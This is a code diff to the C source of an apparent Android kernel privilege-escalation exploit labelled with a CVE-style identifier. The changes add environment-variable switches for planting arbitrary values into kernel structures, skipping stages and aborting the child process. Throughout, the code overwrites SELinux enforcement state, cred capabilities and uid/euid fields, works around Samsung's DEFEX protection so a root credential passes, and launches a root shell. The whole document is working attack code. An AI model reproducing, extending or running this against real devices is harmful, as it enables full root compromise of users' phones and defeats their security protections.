@@ -98,6 +98,11 @@
 #define PLANT_ZERO    0   /* [target] = 0 */
 #define PLANT_PTR     1   /* [target] = stale node address A */
 #define PLANT_SELINUX 2   /* [selinux_state + slide - 7] = 0 */
+#define PLANT_VAL     3   /* [target] = g_plant_val (CVE_PLant_VALUE) */
+static unsigned long long g_plant_val;
+static unsigned long long g_plant_val2;  /* node rb_right (target+8) */
+static unsigned long long g_plant_val3;  /* node rb_left  (target+0x10) */
+static int g_plant_has_val2, g_plant_has_val3;
 
 #define SELINUX_STATE_STATIC (cve98260_active_profile->selinux_state)
 #define CRED_CAP_EFFECTIVE   (CRED_UID_OFF == 4 ? 0x38ULL : 0x40ULL)
@@ -873,9 +878,12 @@ static void build_nodes(unsigned char *buf, unsigned long long V,
         size_t off = (size_t)p * PAGE + base + 0x78;
 
         *(unsigned long long *)(buf + off + 0x00) =
-            (kind == PLANT_PTR) ? A : 0;
-        *(unsigned long long *)(buf + off + 0x08) = 0;
-        *(unsigned long long *)(buf + off + 0x10) = target;
+            (kind == PLANT_PTR) ? A :
+            (kind == PLANT_VAL) ? g_plant_val : 0;
+        *(unsigned long long *)(buf + off + 0x08) =
+            (kind == PLANT_VAL && g_plant_has_val2) ? g_plant_val2 : 0;
+        *(unsigned long long *)(buf + off + 0x10) =
+            (kind == PLANT_VAL) ? g_plant_val3 : target;
     }
 }
 
@@ -2612,10 +2620,16 @@ static void *evict_exec_thread(void *x)
     child_log_open();
     evict_exec_pass_ko();
     {
-        char *const av[] = { (char *)"/proc/self/exe", (char *)"wait",
-                             (char *)((long)x ? "shell" : "verify"), NULL };
+        const char *tgt = getenv("CVE_EXEC_TARGET");
+        char *const av0[] = { (char *)"/proc/self/exe", (char *)"wait",
+                              (char *)((long)x ? "shell" : "verify"), NULL };
+        char *const av1[] = { (char *)"/system/bin/toybox", (char *)"true",
+                              NULL };
 
-        execve("/proc/self/exe", av, cve_child_env());
+        if (tgt && !strcmp(tgt, "toybox"))
+            execve(av1[0], av1, cve_child_env());
+        else
+            execve("/proc/self/exe", av0, cve_child_env());
     }
     _exit(142);
 }
@@ -3378,6 +3392,7 @@ static int cve98260_worker_main(int argc, char **argv)
     unsigned char *raw;
     struct ev *evs;
     int shell_mode = 0, leak_only = 0;
+    int g_plant_abort = 0;  /* plantabort: plant everything, abort the child */
     const char *ksu_mode;
 
     setvbuf(stdout, NULL, _IONBF, 0);
@@ -3417,6 +3432,8 @@ static int cve98260_worker_main(int argc, char **argv)
             return st == 0 ? 0 : 1;
         }
     }
+    if (argc > 1 && !strcmp(argv[1], "plantabort"))
+        g_plant_abort = 1;
     if (argc > 1 && !strcmp(argv[1], "shell"))
         shell_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "leak"))
@@ -3443,6 +3460,22 @@ static int cve98260_worker_main(int argc, char **argv)
     }
 
     pin(g_cpu);
+    {
+        const char *pv = getenv("CVE_PLANT_VALUE");
+        const char *pv2 = getenv("CVE_PLANT_VALUE2");
+        const char *pv3 = getenv("CVE_PLANT_VALUE3");
+
+        if (pv)
+            g_plant_val = strtoull(pv, 0, 0);
+        if (pv2) {
+            g_plant_val2 = strtoull(pv2, 0, 0);
+            g_plant_has_val2 = 1;
+        }
+        if (pv3) {
+            g_plant_val3 = strtoull(pv3, 0, 0);
+            g_plant_has_val3 = 1;
+        }
+    }
     if (cve98260_trace_ids_init(g_cpu, leak_only, 0) != 0) {
         logf("[-] trace event id probe failed\n");
         return 1;
@@ -3570,7 +3603,8 @@ static int cve98260_worker_main(int argc, char **argv)
 
         memset(&r, 0, sizeof(r));
         memset(&rep, 0, sizeof(rep));
-        for (a = 0; a < 6; a++) {
+        r.ok = getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_SELINUX");
+        for (a = 0; a < 6 && !r.ok; a++) {
             int enforce;
 
             logf("[+] selinux plant attempt %d/6\n", a + 1);
@@ -3604,7 +3638,8 @@ static int cve98260_worker_main(int argc, char **argv)
         }
 
         memset(&r, 0, sizeof(r));
-        for (a = 0; a < 6; a++) {
+        r.ok = getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_CAP");
+        for (a = 0; a < 6 && !r.ok; a++) {
             logf("[+] cap plant attempt %d/6\n", a + 1);
             run_plant(R + CRED_CAP_EFFECTIVE, PLANT_PTR, 2, &r, raw, evs);
             if (r.ok) {
@@ -3631,22 +3666,32 @@ static int cve98260_worker_main(int argc, char **argv)
          * setfsuid(0)/setfsgid(0), eliminating the second cred write.
          */
         memset(&r, 0, sizeof(r));
-        for (a = 0; a < 6 && !r.ok; a++) {
-            logf("[+] loader uid/gid plant attempt %d/6\n", a + 1);
-            run_plant(R + CRED_UID_OFF, PLANT_ZERO, 3, &r, raw, evs);
+        if (getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_LOADER")) {
+            r.ok = 1;
+            logf("[+] loader plant skipped\n");
+        } else {
+            for (a = 0; a < 6 && !r.ok; a++) {
+                logf("[+] loader uid/gid plant attempt %d/6\n", a + 1);
+                run_plant(R + CRED_UID_OFF,
+                          getenv("CVE_PLANT_VALUE") ? PLANT_VAL : PLANT_ZERO,
+                          3, &r, raw, evs);
+            }
+            if (!r.ok)
+                park_forever("no loader uid/gid plant");
         }
-        if (!r.ok)
-            park_forever("no loader uid/gid plant");
 
-        if (a55_evict) {
+        if (a55_evict && !getenv("CVE_PLANT_SKIP") &&
+            !getenv("CVE_SKIP_EUID")) {
             /*
              * KDP copies the complete struct cred into cred_jar_ro at
              * commit time, so euid must be zero as well; zeroing uid alone
              * leaves the effective uid at 2000 when setuid() is denied by
              * SELinux policy.
              */
-            if (evict_plant_target(R + CRED_EUID_OFF, PLANT_ZERO, 4, raw,
-                                   evs, "euid", 6))
+            if (evict_plant_target(
+                    R + CRED_EUID_OFF,
+                    getenv("CVE_PLANT_VALUE") ? PLANT_VAL : PLANT_ZERO, 4,
+                    raw, evs, "euid", 6))
                 logf("[!] evict: euid/egid plant never landed; "
                      "releasing anyway\n");
             /*
@@ -3655,7 +3700,8 @@ static int cve98260_worker_main(int argc, char **argv)
              * exec thread is still blocked in de_thread(); the check then
              * takes the no-record path and whitelists the new root cred.
              */
-            if (cve98260_active_profile->defex_creds_fast_hash &&
+            if (!getenv("CVE_DEFEX_SKIP") &&
+                cve98260_active_profile->defex_creds_fast_hash &&
                 C > 0 && C <= 32768) {
                 unsigned long long slot =
                     cve98260_active_profile->defex_creds_fast_hash +
@@ -3671,6 +3717,13 @@ static int cve98260_worker_main(int argc, char **argv)
             } else {
                 logf("[!] evict: defex slot unavailable (pid=%d base=%#llx)\n",
                      C, cve98260_active_profile->defex_creds_fast_hash);
+            }
+            if (g_plant_abort) {
+                logf("[+] evict: plantabort -> aborting child\n");
+                evict_abort(&ev);
+                logf("[+] evict: aborted; plantabort done\n");
+                logf("PLANTABORT_OK\n");
+                return 0;
             }
             logf("[+] evict: releasing child (detach)\n");
             if (evict_release(&ev)) {
